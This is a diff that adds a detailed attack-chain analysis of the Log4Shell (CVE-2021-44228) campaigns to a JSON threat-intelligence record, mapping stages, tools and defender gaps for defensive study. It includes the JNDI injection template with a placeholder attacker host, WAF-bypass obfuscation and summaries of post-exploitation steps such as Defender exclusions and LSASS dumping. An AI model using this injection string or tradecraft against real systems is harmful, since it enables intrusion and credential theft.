@@ -88,7 +88,43 @@
       {"id": "xmrig", "name": "XMRig", "kind": "legit-tool-abused", "role": "Cryptominer deployed by many actors incl. Iranian state actors in US agency"},
       {"id": "cobalt-strike", "name": "Cobalt Strike", "kind": "framework", "role": "Post-exploitation", "mitre_software": "S0154"},
       {"id": "khonsari", "name": "Khonsari ransomware", "kind": "ransomware", "role": "Early ransomware delivered via Log4Shell"},
-      {"id": "mimikatz", "name": "Mimikatz", "kind": "credential-stealer", "role": "Credential harvesting post-exploitation", "mitre_software": "S0002"}
+      {"id": "mimikatz", "name": "Mimikatz", "kind": "credential-stealer", "role": "Credential harvesting post-exploitation", "mitre_software": "S0002"},
+      {
+        "id": "jndi-exploit-kit",
+        "name": "Public JNDI exploit kits (JNDIExploit, JNDI-Injection-Exploit)",
+        "kind": "framework",
+        "role": "Rogue LDAP/RMI servers that return a malicious Java class to vulnerable Log4j hosts; used by APT35 and AQUATIC PANDA"
+      },
+      {
+        "id": "ngrok",
+        "name": "Ngrok",
+        "kind": "legit-tool-abused",
+        "role": "Reverse proxy tunnelling RDP over HTTPS 443 in the Iranian APT intrusion (AA22-320A)"
+      },
+      {
+        "id": "nightsky",
+        "name": "NightSky ransomware",
+        "kind": "ransomware",
+        "role": "Deployed by DEV-0401 after exploiting internet-facing VMware Horizon (Microsoft)"
+      },
+      {
+        "id": "kinsing",
+        "name": "Kinsing / BashMiner coin miners",
+        "kind": "botnet",
+        "role": "Post-exploitation cryptominers named by Microsoft"
+      },
+      {
+        "id": "hazyload",
+        "name": "HazyLoad",
+        "kind": "other",
+        "role": "Lazarus reverse proxy tool used to keep access to Log4Shell-compromised hosts without re-exploiting (Talos)"
+      },
+      {
+        "id": "ninerat",
+        "name": "NineRAT",
+        "kind": "rat-backdoor",
+        "role": "DLang RAT with Telegram C2, deployed by Lazarus after Log4Shell on Horizon servers (Talos)"
+      }
     ],
     "vulnerabilities": [
       {"id": "CVE-2021-44228", "name": "Log4Shell", "vendor": "Apache Software Foundation", "product": "Log4j 2", "zero_day": true},
@@ -170,7 +206,315 @@
   ],
   "data_quality": {
     "confidence": "medium",
-    "gaps": ["No aggregate count of compromised organisations", "No reliable economic estimate", "Belgian MoD details limited to press"],
+    "gaps": ["No aggregate count of compromised organisations", "No reliable economic estimate", "Belgian MoD details limited to press",
+      "Log4Shell attack_chain is a composite of documented campaigns (CSRB, Microsoft, CrowdStrike, Check Point, CISA AA22-320A, Talos), not a single intrusion; per-actor stages are reported/confirmed only for the cited cases, and no aggregate count of compromised organisations exists.",
+      "The CISA Log4j guidance page (sources[1]) was not opened for this chain; Apache's page gives affected/fixed versions but not release dates or the formatMsgNoLookups / trustURLCodebase mitigations, so those are omitted.",
+      "The CSRB found no additional evidence of exploitation before the 9 Dec 2021 disclosure, so the 'zero_day: true' flag on CVE-2021-44228 in tooling reflects the Alibaba private report and public PoC preceding the fixed release, not confirmed earlier in-the-wild use."
+    ],
     "last_reviewed": "2026-11-30"
+  },
+  "attack_chain": {
+    "summary": "A JNDI message-lookup feature added to Log4j 2 in 2013 let any string that reached a log call trigger a JNDI lookup. After a private report on 24 November 2021 and a leaked proof of concept on 9 December, attackers sent strings like ${jndi:ldap://attacker/x} into any logged field (User-Agent and other HTTP headers, email headers, Minecraft chat). The vulnerable JVM contacted the attacker's LDAP/RMI server, received a reference to a malicious Java class, loaded it and ran the command inside the application process. Scanners and botnets exploited it within hours, then cryptominers, Mirai variants, ransomware crews (Khonsari, NightSky) and state actors (Iranian APT35, Chinese AQUATIC PANDA, Lazarus) chained it with PowerShell, credential theft and tunnelling. Four follow-on Log4j CVEs and the sheer number of embedding products made remediation drag on for months.",
+    "stages": [
+      {
+        "seq": 1,
+        "tactic": "resource-development",
+        "title": "JNDI lookup feature, private report and leaked PoC",
+        "description": "In July 2013 a community member contributed a JNDI Lookup plugin that was committed on 18 July 2013 for Log4j 2.0-beta9; JNDI in configuration, log messages and parameters did not protect against attacker-controlled LDAP and other JNDI endpoints, so message lookup substitution allowed code loaded from LDAP servers to run. Chen Zhaojun of Alibaba Cloud Security reported it to the Apache Software Foundation on 24 November 2021. Apache committed a fix on 5 December and tagged 2.15.0-rc1 on 6 December without an advisory; on 9 December a WeChat post by BoundaryX included a redacted PoC screenshot and exploitation was reported on Twitter, so Apache released 2.15.0 and the CVE on 10 December. CVSS 10.0, low complexity, no privileges or user interaction.",
+        "techniques": [
+          "T1588.006"
+        ],
+        "uses": [
+          "CVE-2021-44228"
+        ],
+        "layer": "software-supply-chain",
+        "when": "2013-07-18 to 2021-12-10",
+        "amplifier": true,
+        "amplifier_note": "Public PoC appeared about a day before the fixed release; the flaw sat unnoticed for over eight years",
+        "confidence": "confirmed",
+        "source_refs": [
+          0,
+          2
+        ]
+      },
+      {
+        "seq": 2,
+        "tactic": "reconnaissance",
+        "title": "Internet-wide scanning with callback strings",
+        "description": "Scanning began less than two hours after publication (one technology services company), automated by botnets; Cloudflare saw 400 exploitation attempts per second five days in; Akamai assessed about 57% of first-week exploitation activity came from known malicious actors, while researchers and defenders added scanning noise hard to tell apart from attacks. Probes typically used DNS-logging callbacks (interact.sh, dnslog and similar) to find which servers could reach out.",
+        "techniques": [
+          "T1595.002",
+          "T1595.001"
+        ],
+        "uses": [
+          "CVE-2021-44228"
+        ],
+        "layer": "web-application",
+        "when": "2021-12-09 onward",
+        "amplifier": true,
+        "amplifier_note": "Detection was swamped by benign and opportunistic scanning",
+        "confidence": "confirmed",
+        "source_refs": [
+          0,
+          3,
+          4
+        ]
+      },
+      {
+        "seq": 3,
+        "tactic": "initial-access",
+        "title": "Inject a ${jndi:...} string into any logged field",
+        "description": "The attacker places a string of the form ${jndi:ldap://attacker-domain/...} (protocols ldap, ldaps, rmi, dns, iiop or http) into any input the application logs: HTTP User-Agent and Authorization headers, other request fields, email header fields (sender display name, addresses), or Minecraft chat. Obfuscation with nested lookups such as ${lower:...}/${upper:...} bypassed signature matching, and some payloads embedded Base64 commands for bash or PowerShell.",
+        "techniques": [
+          "T1190",
+          "T1027"
+        ],
+        "uses": [
+          "CVE-2021-44228"
+        ],
+        "layer": "web-application",
+        "when": "2021-12-09 onward",
+        "confidence": "confirmed",
+        "source_refs": [
+          0,
+          2,
+          3,
+          5
+        ]
+      },
+      {
+        "seq": 4,
+        "tactic": "execution",
+        "title": "JNDI lookup to attacker LDAP/RMI server and Java class load",
+        "description": "Log4j resolves the lookup: the vulnerable process contacts the attacker-controlled server, receives a reference and a malicious Java class, and executes it inside the application process (Apache Tomcat under VMware Horizon, javaw.exe for Minecraft, and others). Public exploit kits (JNDIExploit, JNDI-Injection-Exploit) made the rogue server trivial to run, as APT35 and AQUATIC PANDA did. In APT35's case the class ran powershell -ec; others leaked secrets without dropping any payload.",
+        "techniques": [
+          "T1059.001",
+          "T1059.004",
+          "T1203"
+        ],
+        "uses": [
+          "CVE-2021-44228",
+          "jndi-exploit-kit"
+        ],
+        "layer": "web-application",
+        "when": "seconds after injection",
+        "amplifier": true,
+        "amplifier_note": "Unauthenticated RCE in a library embedded in hundreds of millions of devices",
+        "confidence": "confirmed",
+        "source_refs": [
+          0,
+          3,
+          4,
+          5
+        ]
+      },
+      {
+        "seq": 5,
+        "tactic": "defense-evasion",
+        "title": "Staging and cleanup via PowerShell, VBS, Defender exclusions",
+        "description": "Observed follow-on commands include PowerShell Base64 stagers (APT35: WebClient.downloadString from an S3 bucket), an exclusion for all of C:\\ added to Windows Defender followed by a downloaded mde.ps1 that deleted itself (Iranian APT, February 2022), and, in AQUATIC PANDA's case, three VBS files decoded by cscript.exe into an EXE, DLL and DAT for DLL search-order hijacking plus an attempt to stop a third-party EDR service. Binaries were deleted from ProgramData and Windows\\temp afterwards.",
+        "techniques": [
+          "T1562.001",
+          "T1059.001",
+          "T1574.001",
+          "T1070.004"
+        ],
+        "uses": [
+          "CVE-2021-44228",
+          "charmpower"
+        ],
+        "layer": "endpoint-os",
+        "when": "2021-12 to 2022-02",
+        "confidence": "confirmed",
+        "source_refs": [
+          4,
+          5,
+          6
+        ]
+      },
+      {
+        "seq": 6,
+        "tactic": "persistence",
+        "title": "Miners, tunnels and RATs for durable access",
+        "description": "Operators installed XMRig as a daily SYSTEM scheduled task (Iranian APT; RuntimeBroker.exe also created local accounts), Ngrok to proxy RDP over HTTPS 443, Cobalt Strike for credential theft and lateral movement, APT35's modular PowerShell CharmPower with registry Run keys, and, in Lazarus's later Operation Blacksmith, HazyLoad and NineRAT with a Telegram-based C2 to retain access without re-exploiting Log4Shell.",
+        "techniques": [
+          "T1053.005",
+          "T1090",
+          "T1547.001",
+          "T1543.003"
+        ],
+        "uses": [
+          "xmrig",
+          "cobalt-strike",
+          "ngrok",
+          "charmpower",
+          "hazyload",
+          "ninerat"
+        ],
+        "layer": "endpoint-os",
+        "when": "2021-12 to 2023",
+        "confidence": "confirmed",
+        "source_refs": [
+          3,
+          5,
+          6,
+          7
+        ]
+      },
+      {
+        "seq": 7,
+        "tactic": "credential-access",
+        "title": "Credential dumping and domain compromise",
+        "description": "In the federal-network case the actors used RDP with the built-in DefaultAccount to a VDI-KMS host, downloaded PsExec, Mimikatz and Ngrok (about 30 MB from transfer.sh), harvested credentials with Mimikatz, created a rogue domain administrator account, spread over RDP to several hosts, listed domain machines and tried an LSASS dump from Task Manager that antivirus blocked. AQUATIC PANDA tried LSASS dumps with rdrleakdiag.exe and a renamed createdump.exe and compressed the dump with WinRAR. Lazarus created a local admin account 'krtbgt' and used ProcDump and Mimikatz.",
+        "techniques": [
+          "T1003.001",
+          "T1136.002",
+          "T1021.001",
+          "T1078.001"
+        ],
+        "uses": [
+          "mimikatz",
+          "cobalt-strike"
+        ],
+        "layer": "identity-auth",
+        "when": "2021-12 to 2023",
+        "amplifier": true,
+        "amplifier_note": "One Horizon server compromise led to a domain controller in the documented federal case",
+        "confidence": "confirmed",
+        "source_refs": [
+          4,
+          6,
+          7
+        ]
+      },
+      {
+        "seq": 8,
+        "tactic": "impact",
+        "title": "Cryptomining, botnets and ransomware",
+        "description": "Opportunists dropped coin miners (Kinsing, BashMiner, XMRig) and Mirai and other botnet payloads within days. Ransomware followed: Khonsari from compromised Minecraft clients via javaw.exe, and NightSky from DEV-0401 against internet-facing VMware Horizon systems (Microsoft saw Horizon exploitation as early as 4 January 2022; Sophos reported a wave from 19 January). CSRB notes ransomware incidents leveraging Log4j from January to March 2022.",
+        "techniques": [
+          "T1496",
+          "T1486",
+          "T1498"
+        ],
+        "uses": [
+          "xmrig",
+          "khonsari",
+          "nightsky",
+          "kinsing"
+        ],
+        "layer": "enterprise-application",
+        "when": "2021-12 to 2022-03",
+        "confidence": "confirmed",
+        "source_refs": [
+          0,
+          3
+        ]
+      },
+      {
+        "seq": 9,
+        "tactic": "collection",
+        "title": "State-actor espionage use",
+        "description": "APT35 began exploiting about four days after disclosure and used the CharmPower toolkit to collect OS and application inventories, screenshots uploaded by FTP and arbitrary command output via /Api/Session C2. AQUATIC PANDA (China) targeted a large academic institution via Horizon; the Iranian APT in AA22-320A was mining and harvesting credentials; Lazarus used the bug against enterprise servers as late as the 2023 Operation Blacksmith.",
+        "techniques": [
+          "T1113",
+          "T1005",
+          "T1041"
+        ],
+        "uses": [
+          "charmpower",
+          "ninerat"
+        ],
+        "layer": "enterprise-application",
+        "when": "2021-12-13 to 2023",
+        "confidence": "confirmed",
+        "source_refs": [
+          4,
+          5,
+          6,
+          7
+        ]
+      }
+    ],
+    "exploit_combos": [
+      {
+        "name": "Log4j message lookup + JNDI/LDAP remote class loading",
+        "components": [
+          "CVE-2021-44228",
+          "jndi-exploit-kit"
+        ],
+        "why_it_worked": "The logging call, not the application's own logic, resolves the lookup, so any logged string is an injection point; the LDAP/RMI server then supplies the executable class, so the attacker needs only an internet-reachable service that the victim can call out to."
+      },
+      {
+        "name": "Log4Shell + Windows tooling for hands-on intrusion",
+        "components": [
+          "CVE-2021-44228",
+          "mimikatz",
+          "ngrok",
+          "xmrig"
+        ],
+        "why_it_worked": "The vulnerability supplies the initial shell on an internet-facing server (VMware Horizon); Mimikatz and DefaultAccount/RDP give credentials and lateral movement, Ngrok tunnels hide RDP, and XMRig scheduled tasks provide persistence and monetisation."
+      },
+      {
+        "name": "Incomplete fixes",
+        "components": [
+          "CVE-2021-44228",
+          "CVE-2021-45046",
+          "CVE-2021-45105",
+          "CVE-2021-44832"
+        ],
+        "why_it_worked": "2.15.0 left Thread Context Lookup configurations exposed (CVE-2021-45046, fixed in 2.16.0), then a recursion DoS (45105) and a JDBC Appender RCE needing configuration write access (44832) were fixed in 2.17.0, forcing repeat upgrades."
+      }
+    ],
+    "amplifiers": [
+      {
+        "factor": "Ubiquity and invisibility of the library",
+        "explanation": "Log4j is built into thousands of other software packages and hundreds of millions of devices, and many organisations did not know where; volunteers maintained it.",
+        "stages": [
+          1,
+          4
+        ]
+      },
+      {
+        "factor": "Trivial exploitation",
+        "explanation": "Unauthenticated, no user interaction, CVSS 10.0; the attack string can be sent through any field that is logged, including email headers and game chat.",
+        "stages": [
+          3,
+          4
+        ]
+      },
+      {
+        "factor": "Disclosure timing",
+        "explanation": "A PoC went public before a fixed release, and scanners ran within two hours of publication.",
+        "stages": [
+          1,
+          2
+        ]
+      },
+      {
+        "factor": "Noise and patch fatigue",
+        "explanation": "Heavy benign scanning masked real attacks, and repeated follow-on CVEs and incomplete mitigations made defenders re-patch.",
+        "stages": [
+          2,
+          8
+        ]
+      },
+      {
+        "factor": "Internet-exposed servers with outbound access",
+        "explanation": "Servers such as VMware Horizon, reachable from the internet and able to make outbound LDAP/DNS/HTTPS connections, let the callback work and gave a path to domain controllers.",
+        "stages": [
+          4,
+          7
+        ]
+      }
+    ],
+    "defender_gaps": [
+      "No software inventory or SBOM to find embedded Log4j copies",
+      "Unpatched internet-facing VMware Horizon and other Java servers months after the fix",
+      "Outbound LDAP/RMI/DNS from servers to the internet not blocked",
+      "Signature-only WAF rules bypassed by nested ${lower:...} obfuscation",
+      "Defender exclusions, Ngrok, new admin accounts and DefaultAccount use not monitored",
+      "RDP between hosts and flat domain privilege allowed lateral movement to a domain controller"
+    ]
   }
 }
